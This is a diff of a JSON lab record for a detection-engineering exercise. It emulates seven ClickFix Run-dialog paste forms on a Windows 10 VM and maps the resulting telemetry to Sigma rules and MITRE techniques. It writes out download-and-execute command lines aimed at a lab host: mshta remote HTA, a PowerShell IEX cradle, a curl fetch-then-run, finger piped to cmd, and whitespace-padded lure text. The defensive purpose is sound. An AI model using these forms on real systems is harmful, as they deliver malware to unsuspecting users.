@@ -1,175 +1,854 @@
 {
-  "scenario": {
-    "id": "clickfix-runmru-execution",
-    "name": "ClickFix RunMRU to mshta, split-variable cmd, and encoded PowerShell",
-    "kind": "technique-verification",
-    "summary": "A lab-modeled Run-dialog paste execution retrieved a benign HTA, which launched a split-variable command shell and encoded PowerShell staging chain."
+ "scenario": {
+  "id": "clickfix-runmru-execution",
+  "name": "ClickFix execution across remote HTA, PowerShell cradle, cmd downloader, inline mshta, finger downloader, whitespace/hash padding, and bare-interpreter forms",
+  "kind": "technique-verification",
+  "iteration": 3,
+  "summary": "Guest-agent triggers modeled seven Run-dialog paste forms across the original A-E run and a merged F-G follow-on. Each produced a RunMRU EID 13 value and form-specific endpoint evidence. The alert tier matches Forms A-F, with Form F covered by its lure branch; the hunt tier matches Forms F and G through their bare powershell tokens, intentionally overlapping on Form F.",
+  "coverage": {
+   "verified": 7,
+   "denominator": 10,
+   "coverage_ratio": "7/10",
+   "ratio": 0.7,
+   "floor": 0.6,
+   "result": "pass",
+   "open_windows_scenarios": 3
+  }
+ },
+ "follow_on_findings": {
+  "padding_positive_sample": "Form F, RunMRU record 48010, is the lab's first positive with 120 spaces followed by a # lure decoy. The clean and prior positive corpora contained no hash-padding sample, so the upstream padding rules were previously ungradeable. The local alert tier now matches Form F through a lure-keyword branch grounded in this value and upstream f5fe36cf's lure list; no dedicated local padding rule is shipped.",
+  "hunt_tier_now_exercised": "Forms F and G, RunMRU records 48010 and 53135, match registry_set_runmru_interpreter_or_lolbin.yml through the bare powershell token. Form F intentionally overlaps the alert tier through its lure branch; Form G does not match the alert tier because it has no strong command or lure construct.",
+  "network": "Forms F and G used local Set-Content only. evidence/safety/check-lab-scope-fg.json reports PASS with zero EID 3/EID 22 in the 07:29 window, and evidence/safety/manual-network-scope-fg.txt records zero results from the full wevtutil export."
+ },
+ "environment": {
+  "topology_ref": "NETWORK.md",
+  "target": {
+   "hostname": "win10inv",
+   "vm_id": 120,
+   "operating_system": "Windows 10",
+   "build": "19045",
+   "ipv4": "192.168.1.70",
+   "network": "192.168.1.0/24"
   },
-  "environment": {
-    "target": {
-      "hostname": "win10inv",
-      "vm_id": 120,
-      "operating_system": "Windows 10",
-      "build": "19045",
-      "ipv4": "192.168.1.70"
-    },
-    "payload_host": {
-      "hostname": "kali",
-      "ipv4": "192.168.4.50",
-      "port": 8080,
-      "purpose": "lab-internal benign payload host and sink"
-    },
-    "baseline_snapshot": "win_verify_baseline",
-    "network_scope": {
-      "lab_networks": [
-        "192.168.1.0/24",
-        "192.168.4.0/24"
-      ],
-      "public_destinations": false
-    },
-    "sensors": {
-      "sysmon": "verification-grade Sysmon (EID 1, 3, 5, 11, 12, 13, and 22 present)",
-      "powershell": "Script Block Logging EID 4104 and Module Logging EID 4103",
-      "security": "Security process creation EID 4688",
-      "nsm": "none; no Zeek or Suricata"
-    }
+  "payload_host": {
+   "hostname": "kali",
+   "ipv4": "192.168.4.50",
+   "ports": [
+    8080,
+    79
+   ],
+   "network": "192.168.4.0/24",
+   "purpose": "lab-internal benign HTTP/finger payload host and callback sink"
   },
-  "tool": {
-    "name": "ClickFix",
-    "type": "technique",
-    "payloads": [
-      {
-        "name": "verify.hta",
-        "location": "http://192.168.4.50:8080/verify.hta",
-        "safety": "benign lab payload"
-      },
-      {
-        "name": "staged PowerShell response",
-        "location": "http://192.168.4.50:8080/stage2",
-        "safety": "benign marker-writing and lab sink payload"
-      }
+  "management_context": {
+   "network": "10.9.0.0/24",
+   "role": "control plane only",
+   "attack_destination": false
+  },
+  "baseline_snapshot": "win_verify_baseline",
+  "sensors": {
+   "sysmon": "Sysmon process, network, file, registry, and DNS telemetry (EID 1, 3, 5, 11, 12, 13, and 22 present)",
+   "powershell": "Script Block Logging EID 4104 and Module Logging EID 4103",
+   "security": "Security process creation EID 4688",
+   "nsm": "none; no Zeek or Suricata in the .21 lab",
+   "network_dimension": "endpoint-only Sysmon EID 3/EID 22 plus kali HTTP and finger application logs",
+   "lab_capability_ref": "../../../../playbooks/lab-capabilities.md"
+  }
+ },
+ "safety": {
+  "claim": "No traffic attributable to the declared attack tools (mshta/powershell/cmd/curl/finger) left the lab — they contacted only 192.168.4.50 (ports 8080/79); the only off-lab traffic was OS telemetry (svchost.exe to public DNS resolvers), recorded in the check-lab-scope.py manifest via EID3 attribution (no NSM in .21).",
+  "attack_tool_eid3_in_supplied_telemetry": [
+   {
+    "form": "A",
+    "record_ids": [
+     43749,
+     43750,
+     43755
     ],
-    "operator_actions": [
-      "Hosted verify.hta, the staged PowerShell response, and sink endpoints on kali at 192.168.4.50:8080.",
-      "Used the Proxmox guest agent to run C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\\lab\\victim-run.ps1 as NT AUTHORITY\\SYSTEM on win10inv.",
-      "The trigger script wrote RunMRU value a and MRUList, started C:\\Windows\\System32\\mshta.exe with the verify.hta URL, waited 14 seconds, and checked the two benign marker files."
+    "images": [
+     "mshta.exe",
+     "powershell.exe"
     ],
-    "run_window_utc": {
-      "start": "2026-12-10T12:38:52Z",
-      "end": "2026-12-10T12:39:07Z"
-    }
+    "destination": "192.168.4.50:8080"
+   },
+   {
+    "form": "B",
+    "record_ids": [
+     44050,
+     44051
+    ],
+    "images": [
+     "powershell.exe"
+    ],
+    "destination": "192.168.4.50:8080"
+   },
+   {
+    "form": "C",
+    "record_ids": [
+     44408,
+     44409
+    ],
+    "images": [
+     "curl.exe",
+     "powershell.exe"
+    ],
+    "destination": "192.168.4.50:8080"
+   },
+   {
+    "form": "D",
+    "record_ids": [],
+    "images": [],
+    "destination": "none observed"
+   },
+   {
+    "form": "E",
+    "record_ids": [
+     44738
+    ],
+    "images": [
+     "finger.exe (attributed by PID 5148 and matching 15:08:35.955Z event time; EID 3 Image is <unknown process>)"
+    ],
+    "destination": "192.168.4.50:79"
+   },
+   {
+    "form": "F",
+    "record_ids": [],
+    "images": [],
+    "destination": "none observed; local Set-Content only"
+   },
+   {
+    "form": "G",
+    "record_ids": [],
+    "images": [],
+    "destination": "none observed; local Set-Content only"
+   }
+  ],
+  "follow_on_safety": {
+   "result": "PASS",
+   "scope": "Forms F and G used local Set-Content only and produced no network telemetry in the 2026-12-11 07:29 UTC window.",
+   "automated_ref": "evidence/safety/check-lab-scope-fg.json",
+   "automated_result": "0 EID 3 and 0 EID 22 events",
+   "manual_ref": "evidence/safety/manual-network-scope-fg.txt",
+   "manual_result": "full wevtutil export returned 0"
   },
-  "observed_techniques": [
+  "off_lab_os_telemetry": {
+   "image": "svchost.exe",
+   "destination": "public DNS resolvers",
+   "service": "DNS",
+   "attribution": "post-run check-lab-scope.py manifest using EID 3",
+   "nsm_available": false,
+   "manifest_in_committed_tree": true,
+   "present_in_clickfix_telemetry_json": false,
+   "provenance_note": "The A-E stage2 Resolve-DnsName clickfix-stage3.lab step reached a public resolver through OS svchost.exe. The separate check-lab-scope record reports this OS-mediated DNS lookup; it is recorded, not judged, and is not re-derived from the 300-event normalized export.",
+   "future_recommendation": "Use a lab resolver or remove the Resolve-DnsName step in future runs."
+  }
+ },
+ "tool": {
+  "name": "ClickFix",
+  "type": "technique",
+  "trigger": {
+   "method": "Proxmox guest agent",
+   "command": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\\lab\\victim-run-iter3.ps1",
+   "follow_on_command": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\\lab\\victim-run-FG.ps1",
+   "user": "NT AUTHORITY\\SYSTEM",
+   "script_block_record_id": 782,
+   "follow_on_script_block_record_id": 781,
+   "lineage_note": "Every top process is parented by the trigger PowerShell, not explorer.exe. The modeled RunMRU values are under HKU\\.DEFAULT, not HKU\\<SID>."
+  },
+  "run_window_utc": {
+   "start": "2026-12-10T15:08:03Z",
+   "end": "2026-12-10T15:08:43Z"
+  },
+  "follow_on_run_window_utc": {
+   "start": "2026-12-11T07:29:18Z",
+   "end": "2026-12-11T07:29:31Z",
+   "evidence_merge": "follow-on run merged into evidence/clickfix-telemetry.json"
+  },
+  "launch_actions": [
+   {
+    "form": "A",
+    "name": "remote HTA",
+    "modeled_runmru_command": "mshta http://192.168.4.50:8080/verify.hta",
+    "runmru_target": "HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\a",
+    "runmru_eid13_record_id": 42803,
+    "launch": "C:\\Windows\\System32\\mshta.exe http://192.168.4.50:8080/verify.hta",
+    "launch_record_id": 42815,
+    "observed_chain": "mshta.exe -> cmd.exe (/c set x=pow&& set y=ershell&& call %x%%y% ... -EncodedCommand) -> powershell.exe -EncodedCommand",
+    "chain_record_ids": [
+     42815,
+     42914,
+     42925
+    ],
+    "network_record_ids": [
+     43749,
+     43750,
+     43755
+    ],
+    "file_record_ids": [
+     42909,
+     43108,
+     43249
+    ]
+   },
+   {
+    "form": "B",
+    "name": "PowerShell IEX download cradle",
+    "modeled_runmru_command": "powershell -NoProfile -WindowStyle Hidden -Command \"IEX (New-Object Net.WebClient).DownloadString('http://192.168.4.50:8080/cradle')\"",
+    "runmru_target": "HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\b",
+    "runmru_eid13_record_id": 43779,
+    "launch_record_id": 43781,
+    "observed_chain": "one payload powershell.exe process; conhost is telemetry support, not another payload interpreter",
+    "network_record_ids": [
+     44050,
+     44051
+    ],
+    "powershell_record_ids": [
+     851,
+     853
+    ],
+    "file_record_id": 44039
+   },
+   {
+    "form": "C",
+    "name": "cmd curl downloader",
+    "modeled_runmru_command": "cmd /c curl.exe -s http://192.168.4.50:8080/cmddl -o %TEMP%\\c.ps1 & powershell.exe -ExecutionPolicy Bypass -File %TEMP%\\c.ps1",
+    "eid13_details_note": "Record 44080 renders the percent signs as %%TEMP%% in Sysmon Details.",
+    "runmru_target": "HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\c",
+    "runmru_eid13_record_id": 44080,
+    "launch_record_id": 44082,
+    "observed_chain": "cmd.exe -> curl.exe -s http://192.168.4.50:8080/cmddl -o C:\\Windows\\TEMP\\c.ps1; cmd.exe -> powershell.exe -ExecutionPolicy Bypass -File C:\\Windows\\TEMP\\c.ps1",
+    "chain_record_ids": [
+     44082,
+     44084,
+     44087
+    ],
+    "network_record_ids": [
+     44408,
+     44409
+    ],
+    "file_record_ids": [
+     44085,
+     44264
+    ],
+    "powershell_record_id": 866
+   },
+   {
+    "form": "D",
+    "name": "inline mshta vbscript scriptlet",
+    "modeled_runmru_command": "mshta vbscript:Execute(\"CreateObject(\"\"Scripting.FileSystemObject\"\").CreateTextFile(\"\"C:\\Users\\Public\\clickfix-marker-D.txt\"\",True).WriteLine(\"\"lab-mshta-inline-noChild\"\") : window.close\")",
+    "runmru_target": "HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\d",
+    "runmru_eid13_record_id": 44440,
+    "launch_record_id": 44442,
+    "observed_chain": "single mshta.exe process; no child interpreter observed",
+    "network": "none observed",
+    "file_record_id": 44453
+   },
+   {
+    "form": "E",
+    "name": "finger-protocol downloader piped to cmd",
+    "modeled_runmru_command": "finger lab@192.168.4.50 | cmd",
+    "runmru_target": "HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\e",
+    "runmru_eid13_record_id": 44471,
+    "launch": "C:\\Windows\\System32\\cmd.exe /c finger lab@192.168.4.50 | cmd",
+    "launch_record_id": 44473,
+    "observed_chain": "cmd.exe -> finger.exe and cmd.exe -> cmd.exe -> powershell.exe, with the finger response piped into cmd",
+    "chain_record_ids": [
+     44473,
+     44481,
+     44482,
+     44489
+    ],
+    "network_record_id": 44738,
+    "network_attribution": "TCP 79 to 192.168.4.50; EID 3 PID 5148 and time 15:08:35.955Z match finger process record 44481",
+    "powershell_record_id": 882,
+    "file_record_id": 44668
+   },
+   {
+    "form": "F",
+    "name": "whitespace and hash lure padding",
+    "modeled_runmru_command": "powershell -NoProfile -Command \"Set-Content -Path 'C:\\Users\\Public\\clickfix-marker-F.txt' -Value 'formF whitespace-hash padding'\" [120 spaces] # verify you are human - do not close this window - captcha token 7f3a",
+    "padding_space_count": 120,
+    "runmru_target": "HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\f",
+    "runmru_eid13_record_id": 48010,
+    "launch_record_id": 48022,
+    "observed_chain": "one local powershell.exe Set-Content process; the whitespace and hash comment are the Run-box lure-hiding mechanism",
+    "network": "none observed; zero EID 3 events in the follow-on window",
+    "powershell_record_id": 790,
+    "file_record_id": 48275,
+    "attack_id": "T1027.010"
+   },
+   {
+    "form": "G",
+    "name": "bare interpreter / LOLBIN-only paste",
+    "modeled_runmru_command": "powershell -NoProfile -Command \"Set-Content -Path 'C:\\Users\\Public\\clickfix-marker-G.txt' -Value 'formG bare-interpreter'\"",
+    "runmru_target": "HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\g",
+    "runmru_eid13_record_id": 53135,
+    "launch_record_id": 53137,
+    "observed_chain": "one local powershell.exe Set-Content process",
+    "network": "none observed; zero EID 3 events in the follow-on window",
+    "powershell_record_id": 801,
+    "file_record_id": 53318,
+    "rule_tier_result": "matches registry_set_runmru_interpreter_or_lolbin.yml via the bare powershell token; does not match registry_set_clickfix_runmru_download.yml because no strong command or lure construct is present"
+   }
+  ]
+ },
+ "benign_payloads": [
+  {
+   "name": "verify.hta",
+   "ref": "evidence/payloads/verify.hta",
+   "sha256": "dd2e8246c643f439d270510877ce3f20467cee2e49dd159914a64b5cdab559b1",
+   "purpose": "Form A remote HTA",
+   "present_in_committed_tree": true,
+   "hash_verified": true
+  },
+  {
+   "name": "server.py",
+   "ref": "evidence/payloads/server.py",
+   "sha256": "4bb6b7b0071f3ff71613f9cbfa161500ef3d0fa057ede2b4d7e9c022a85cf870",
+   "purpose": "benign kali HTTP payload and callback service",
+   "present_in_committed_tree": true,
+   "hash_verified": true
+  },
+  {
+   "name": "stage1-decoded.ps1",
+   "ref": "evidence/payloads/stage1-decoded.ps1",
+   "sha256": "755f8f5e1a54785247bf72cb451576b8d19fe5fd9f67bd8beae6d67b0b94c9ee",
+   "purpose": "decoded benign Form A PowerShell stage",
+   "present_in_committed_tree": true,
+   "hash_verified": true
+  }
+ ],
+ "payload_hash_manifest": "evidence/payloads/SHA256SUMS.txt",
+ "observed_techniques": [
+  {
+   "attack_id": "T1204.002",
+   "name": "User Execution: Malicious File / malicious-paste track mapping",
+   "forms": [
+    "A",
+    "B",
+    "C",
+    "D",
+    "E",
+    "F",
+    "G"
+   ],
+   "exercise": "The trigger modeled paste-and-enter by writing each command to RunMRU and launching it. No human GUI paste occurred."
+  },
+  {
+   "attack_id": "T1218.005",
+   "name": "System Binary Proxy Execution: Mshta",
+   "forms": [
+    "A",
+    "D"
+   ],
+   "exercise": "Form A used mshta for a remote HTA and Form D used an inline vbscript scriptlet inside mshta."
+  },
+  {
+   "attack_id": "T1059.001",
+   "name": "Command and Scripting Interpreter: PowerShell",
+   "forms": [
+    "A",
+    "B",
+    "C",
+    "E",
+    "F",
+    "G"
+   ],
+   "exercise": "Forms A, B, and C launched their PowerShell stages directly; Form E's finger response was piped through cmd and launched PowerShell; Forms F and G ran local PowerShell Set-Content marker commands."
+  },
+  {
+   "attack_id": "T1105",
+   "name": "Ingress Tool Transfer",
+   "forms": [
+    "C",
+    "E"
+   ],
+   "exercise": "Form C used curl to retrieve c.ps1 over HTTP. Form E used finger over TCP 79 to retrieve a benign command stream that cmd executed."
+  },
+  {
+   "attack_id": "T1027.010",
+   "name": "Obfuscated Files or Information: Command Obfuscation",
+   "forms": [
+    "F"
+   ],
+   "exercise": "Form F placed 120 spaces before a hash-comment decoy so the real PowerShell Set-Content command was hidden outside the visible Run-box area."
+  }
+ ],
+ "observed_signals": [
+  {
+   "dimension": "registry",
+   "per_form": {
+    "A": "RunMRU a EID 13 record 42803: remote mshta command.",
+    "B": "RunMRU b EID 13 record 43779: PowerShell IEX/WebClient/DownloadString cradle.",
+    "C": "RunMRU c EID 13 record 44080: cmd, curl URL/output, and PowerShell -File command.",
+    "D": "RunMRU d EID 13 record 44440: mshta inline vbscript Execute/CreateTextFile command.",
+    "E": "RunMRU e EID 13 record 44471: finger lab@192.168.4.50 piped to cmd.",
+    "F": "RunMRU f EID 13 record 48010: local PowerShell Set-Content command, 120 spaces, then # verify you are human ... captcha token 7f3a; matches the alert lure branch and the hunt-tier powershell branch.",
+    "G": "RunMRU g EID 13 record 53135: bare powershell token with local Set-Content and no strong command or lure construct; hunt-tier match only."
+   }
+  },
+  {
+   "dimension": "process",
+   "per_form": {
+    "A": "Sysmon EID 1 records 42815/42914/42925 and Security 4688 records 29461/29463 show mshta -> cmd -> PowerShell. The top mshta parent is the guest-agent trigger PowerShell, not Explorer.",
+    "B": "Sysmon record 43781 and Security record 29467 show the PowerShell cradle.",
+    "C": "Sysmon records 44082/44084/44087 and Security records 29470/29472/29473 show cmd -> curl and cmd -> PowerShell.",
+    "D": "Sysmon record 44442 and Security record 29479 show one mshta process with no observed child.",
+    "E": "Sysmon records 44473/44481/44482/44489 and Security records 29481/29483/29485 show cmd -> finger and cmd -> cmd -> PowerShell.",
+    "F": "Sysmon EID 1 record 48022 shows the local PowerShell Set-Content marker process.",
+    "G": "Sysmon EID 1 record 53137 shows the local PowerShell Set-Content marker process."
+   }
+  },
+  {
+   "dimension": "network",
+   "per_form": {
+    "A": "EID 3 records 43749/43750/43755 show mshta and PowerShell reaching 192.168.4.50:8080; EID 22 records the stage DNS lookup.",
+    "B": "EID 3 records 44050/44051 show the cradle PowerShell reaching 192.168.4.50:8080 twice.",
+    "C": "EID 3 records 44408/44409 attribute the HTTP transfer to curl and callback to PowerShell at 192.168.4.50:8080.",
+    "D": "None observed for Form D's mshta process.",
+    "E": "EID 3 record 44738 shows TCP 79 to 192.168.4.50. PID 5148 and timestamp correlate it to finger record 44481 despite the network event's <unknown process> Image.",
+    "F": "None observed; the form used local Set-Content only.",
+    "G": "None observed; the form used local Set-Content only."
+   },
+   "nsm": "none; endpoint EID 3/EID 22 and kali application logs only"
+  },
+  {
+   "dimension": "powershell",
+   "per_form": {
+    "A": "EID 4104 records 791/794 expose the decoded first stage and returned benign second stage.",
+    "B": "EID 4104 records 851/853 expose the IEX/WebClient cradle and returned benign stage.",
+    "C": "EID 4104 record 866 exposes c.ps1 and its benign marker/callback actions.",
+    "D": "None for the payload; it executes entirely inside mshta.",
+    "E": "EID 4104 record 882 exposes the finger-delivered Set-Content marker command.",
+    "F": "EID 4104 record 790 exposes the local Set-Content marker command.",
+    "G": "EID 4104 record 801 exposes the local Set-Content marker command."
+   }
+  },
+  {
+   "dimension": "file",
+   "per_form": {
+    "A": "EID 11 record 42909 is cached verify[1].hta; records 43108/43249 are markers 1 and 2.",
+    "B": "EID 11 record 44039 is clickfix-marker-B.txt.",
+    "C": "EID 11 record 44085 is C:\\Windows\\Temp\\c.ps1; record 44264 is clickfix-marker-C.txt.",
+    "D": "EID 11 record 44453 is clickfix-marker-D.txt, written by mshta.",
+    "E": "EID 11 record 44668 is clickfix-marker-E.txt, written by the PowerShell process launched from the finger-to-cmd chain.",
+    "F": "EID 11 record 48275 is clickfix-marker-F.txt, written by the Form-F PowerShell process.",
+    "G": "EID 11 record 53318 is clickfix-marker-G.txt, written by the Form-G PowerShell process."
+   }
+  }
+ ],
+ "evidence": [
+  {
+   "ref": "evidence/clickfix-telemetry.json",
+   "format": "JSON array of normalized Windows events",
+   "event_count": 300,
+   "time_range_utc": {
+    "first": "2026-12-10T15:08:00.1615089Z",
+    "last": "2026-12-11T07:29:31.4686240Z"
+   },
+   "scope_note": "The export includes preflight and post-run confirmation events around the original A-E window and the merged 2026-12-11T07:29:18Z-07:29:31Z F-G follow-on window."
+  },
+  {
+   "ref": "evidence/kali-callback.log",
+   "format": "operator-side HTTP callback log",
+   "shows": [
+    "Form A /verify.hta, /stage2, and /done",
+    "Form B /cradle and /doneB",
+    "Form C /cmddl and /doneC"
+   ]
+  },
+  {
+   "ref": "evidence/kali-finger.log",
+   "format": "operator-side finger service log",
+   "shows": [
+    "Form E request from 192.168.1.70 for user lab at 2026-12-10T15:08:36.513546Z"
+   ]
+  },
+  {
+   "ref": "evidence/payloads/",
+   "format": "declared benign payload directory",
+   "present_in_committed_tree": true,
+   "hash_verified": true,
+   "shows": [
+    "verify.hta",
+    "server.py",
+    "stage1-decoded.ps1",
+    "SHA256SUMS.txt"
+   ]
+  },
+  {
+   "ref": "evidence/payloads/SHA256SUMS.txt",
+   "format": "SHA-256 safety hash manifest for evidence/payloads/",
+   "rehash_status": "verified against the three committed payload files"
+  },
+  {
+   "ref": "post-run check-lab-scope.py manifest",
+   "format": "safety scope manifest with Sysmon EID 3 attribution",
+   "present_in_committed_tree": true,
+   "shows": "Declared attack tools stayed lab-internal; the stage2 Resolve-DnsName step caused an OS svchost.exe lookup to a public resolver, recorded but not judged."
+  },
+  {
+   "ref": "evidence/safety/check-lab-scope-fg.json",
+   "format": "follow-on safety scope result",
+   "result": "PASS",
+   "shows": "Forms F/G produced 0 EID 3 and 0 EID 22 events in the 07:29 UTC window."
+  },
+  {
+   "ref": "evidence/safety/manual-network-scope-fg.txt",
+   "format": "manual full wevtutil network-scope export",
+   "shows": "The full export returned 0; Forms F/G were local-only."
+  }
+ ],
+ "sigma": [
+  {
+   "ref": "sigma/registry_set_clickfix_runmru_download.yml",
+   "tier": "precise-alert",
+   "status": "experimental",
+   "forms_matched": [
+    "A",
+    "B",
+    "C",
+    "D",
+    "E",
+    "F"
+   ],
+   "matching_record_ids": [
+    42803,
+    43779,
+    44080,
+    44440,
+    44471,
+    48010
+   ],
+   "telemetry_result": "matches verified non-MRUList RunMRU values A-F: A record 42803 via http://, B record 43779 via IEX/http://, C record 44080 via http://, D record 44440 via mshta vbscript:, E record 44471 via finger/pipe-to-cmd, and F record 48010 via selection_alert_lure. It does not match Form G record 53135, which has only a bare powershell token and local Set-Content command.",
+   "provisional_precision": {
+    "fp_likelihood": "medium",
+    "precision_notes": "The clean corpus contains only about six RunMRU writes and about three human Run-dialog values, so zero matches do not establish a low-FP rate. Bare UNC and loose wget, curl, and -o substrings moved to the broad hunt tier; DavWWWRoot retains specific WebDAV coverage. The lure branch uses specific ClickFix wording grounded in Form F, but benign support text can still collide.",
+    "recommended_role": "alert",
+    "level": "high"
+   },
+   "measured_precision": {
+    "fp_likelihood": "medium",
+    "recommended_role": "alert",
+    "level": "high",
+    "harness_verdict": "no-corpus-coverage",
+    "fp_count": 0,
+    "fp_share_of_category_percent": 0.0,
+    "category_denominator": 1151508,
+    "detection_hit": false,
+    "measured_fp_likelihood_floor": "low",
+    "reconciliation": "auditor raised: measured floor low, auditor medium -> using medium"
+   }
+  },
+  {
+   "ref": "sigma/registry_set_runmru_interpreter_or_lolbin.yml",
+   "tier": "broad-hunt",
+   "status": "experimental",
+   "forms_matched": [
+    "F",
+    "G"
+   ],
+   "matching_record_ids": [
+    48010,
+    53135
+   ],
+   "forms_not_matched": {
+    "A": "Excluded from the hunt tier because the value contains the alert-tier http:// construct.",
+    "B": "Excluded from the hunt tier because the value contains alert-tier IEX, DownloadString, Net.WebClient, hidden-window, and http:// constructs.",
+    "C": "Excluded from the hunt tier because the value contains the strong alert-tier http:// construct.",
+    "D": "Excluded from the hunt tier because the value contains the alert-tier mshta vbscript: construct.",
+    "E": "Excluded from the hunt tier because the value contains the alert-tier finger and pipe-to-cmd constructs."
+   },
+   "telemetry_result": "Forms F and G exercise this tier in lab telemetry: records 48010 and 53135 both match the bare powershell token and are not filtered by a strong alert command construct. Form F also matches the alert tier's lure branch, so the overlap is intentional; Form G remains hunt-only.",
+   "provisional_precision": {
+    "fp_likelihood": "high",
+    "precision_notes": "This is a correlation lead that matches the SharpRDP-style bare powershell.exe\\1 value, loose UNC/download substrings, and routine administrator paste alike. The clean corpus has only about three human RunMRU samples, including cmd. Lure-only alert values can overlap when they also contain an interpreter, as Form F does.",
+    "recommended_role": "hunt",
+    "level": "low"
+   },
+   "measured_precision": {
+    "fp_likelihood": "high",
+    "recommended_role": "hunt",
+    "level": "low",
+    "harness_verdict": "pass",
+    "fp_count": 1,
+    "fp_share_of_category_percent": 8.7e-05,
+    "category_denominator": 1151508,
+    "detection_hit": true,
+    "measured_fp_likelihood_floor": "low",
+    "reconciliation": "auditor raised: measured floor low, auditor high -> using high"
+   }
+  },
+  {
+   "ref": "sigma/proc_creation_mshta_spawns_shell.yml",
+   "tier": "supporting",
+   "status": "experimental",
+   "forms_matched": [
+    "A"
+   ],
+   "matching_record_ids": [
+    42914
+   ],
+   "forms_not_matched": {
+    "B": "No mshta parent.",
+    "C": "No mshta parent.",
+    "D": "Measured blind spot: the inline scriptlet stayed in mshta and spawned no interpreter.",
+    "E": "No mshta parent."
+   },
+   "upstream_position": "Equivalent SigmaHQ suspicious-child-of-mshta coverage exists; retain only as a portable complementary hunt.",
+   "provisional_precision": {
+    "fp_likelihood": "medium",
+    "precision_notes": "Legacy HTA automation can launch interpreter children.",
+    "recommended_role": "hunt",
+    "level": "medium"
+   },
+   "measured_precision": {
+    "fp_likelihood": "medium",
+    "recommended_role": "hunt",
+    "level": "medium",
+    "harness_verdict": "no-corpus-coverage",
+    "fp_count": 0,
+    "fp_share_of_category_percent": 0.0,
+    "category_denominator": 23695,
+    "detection_hit": false,
+    "measured_fp_likelihood_floor": "low",
+    "reconciliation": "auditor raised: measured floor low, auditor medium -> using medium"
+   }
+  },
+  {
+   "ref": "sigma/proc_creation_runmru_split_var_encoded_powershell.yml",
+   "tier": "supporting",
+   "status": "experimental",
+   "forms_matched": [
+    "A"
+   ],
+   "matching_record_ids": [
+    42914
+   ],
+   "generality": "Uses set , call %, and EncodedCommand; it does not pin x, y, or any other variable name.",
+   "coverage_bar": "Covers the cmd.exe runtime-assembly layer where the interpreter name is absent and built from environment-variable fragments before -EncodedCommand. SigmaHQ's encoded-PowerShell rule sees the child, not this parent obfuscation.",
+   "provisional_precision": {
+    "fp_likelihood": "low",
+    "precision_notes": "The conjunction is specific but can occur in authorized testing or unusual batch wrappers.",
+    "recommended_role": "hunt",
+    "level": "medium"
+   },
+   "measured_precision": {
+    "fp_likelihood": "low",
+    "recommended_role": "hunt",
+    "level": "medium",
+    "harness_verdict": "no-corpus-coverage",
+    "fp_count": 0,
+    "fp_share_of_category_percent": 0.0,
+    "category_denominator": 23695,
+    "detection_hit": false,
+    "measured_fp_likelihood_floor": "low",
+    "reconciliation": null
+   }
+  },
+  {
+   "ref": "sigma/proc_creation_cmd_child_http_download_to_file.yml",
+   "tier": "supporting",
+   "status": "experimental",
+   "forms_matched": [
+    "C"
+   ],
+   "matching_record_ids": [
+    44084
+   ],
+   "forms_not_matched": {
+    "E": "finger uses TCP 79, has no HTTP(S) URL or file-output switch, and pipes returned commands to cmd rather than writing the transfer to a file"
+   },
+   "coverage_bar": "Behavior-based T1105 support for a cmd child with a remote HTTP(S) URL and file-output argument without requiring a downloader image name.",
+   "provisional_precision": {
+    "fp_likelihood": "medium",
+    "precision_notes": "Legitimate build, deployment, and administrator batch jobs can fetch remote artifacts to disk.",
+    "recommended_role": "hunt",
+    "level": "medium"
+   },
+   "measured_precision": {
+    "fp_likelihood": "medium",
+    "recommended_role": "hunt",
+    "level": "medium",
+    "harness_verdict": "pass",
+    "fp_count": 0,
+    "fp_share_of_category_percent": 0.0,
+    "category_denominator": 23695,
+    "detection_hit": true,
+    "measured_fp_likelihood_floor": "low",
+    "reconciliation": "auditor raised: measured floor low, auditor medium -> using medium"
+   }
+  }
+ ],
+ "upstream": [
+  {
+   "source": "SigmaHQ/sigma",
+   "rule": "registry_set_runmru_command_execution.yml",
+   "rule_id_prefix": "f9d091f6",
+   "forms": [
+    "A",
+    "B",
+    "C",
+    "D",
+    "E",
+    "F",
+    "G"
+   ],
+   "upstream_level": "low",
+   "disposition": "adopt as the broad RunMRU hunt baseline",
+   "coverage_note": "Its broad RunMRU command-token logic catches all seven verified forms; the local additive claim remains the measured precise-alert behavior for strong command/lure constructs plus the locally exercised hunt-tier behavior for Forms F and G."
+  },
+  {
+   "source": "SigmaHQ/sigma",
+   "rules": [
     {
-      "attack_id": "T1204.002",
-      "name": "User Execution / malicious-paste step (track mapping)",
-      "exercise": "The SYSTEM trigger modeled the Run-dialog paste-and-enter action by writing the command into RunMRU and starting mshta; no human GUI paste was performed."
+     "rule": "registry_set_susp_runmru_space_character.yml",
+     "rule_id_prefix": "7a1b4c5e"
     },
     {
-      "attack_id": "T1218.005",
-      "name": "MSHTA",
-      "exercise": "mshta retrieved and ran a remote lab HTA, then spawned cmd.exe."
+     "rule": "proc_creation_win_susp_clickfix_filefix_whitespace_padding.yml",
+     "rule_id_prefix": "3ae9974a"
     },
     {
-      "attack_id": "T1059.001",
-      "name": "PowerShell",
-      "exercise": "cmd reconstructed the interpreter name from split variables and launched a hidden EncodedCommand that retrieved and invoked a second benign stage."
+     "rule": "proc_creation_win_susp_clickfix_filefix_execution.yml",
+     "rule_id_prefix": "d487ed4a",
+     "hard_requires": "#"
     }
-  ],
-  "observed_signals": [
-    {
-      "dimension": "registry",
-      "signal": "Sysmon EID 13 set HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\a to mshta http://192.168.4.50:8080/verify.hta\\1 and set MRUList to a."
-    },
-    {
-      "dimension": "process",
